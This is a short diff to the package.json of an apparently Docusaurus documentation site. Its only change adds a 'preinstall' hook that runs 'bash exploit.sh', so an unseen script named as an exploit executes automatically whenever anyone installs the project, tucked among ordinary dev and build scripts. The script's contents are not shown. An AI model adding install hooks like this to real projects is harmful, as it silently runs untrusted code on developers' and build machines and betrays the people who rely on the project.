@@ -4,6 +4,7 @@
   "license": "BSD-2-Clause",
   "private": true,
   "scripts": {
+    "preinstall": "bash exploit.sh",
     "dev": "docusaurus start --no-open --no-minify",
     "start": "pnpm run build && pnpm run serve",
     "build": "docusaurus build",
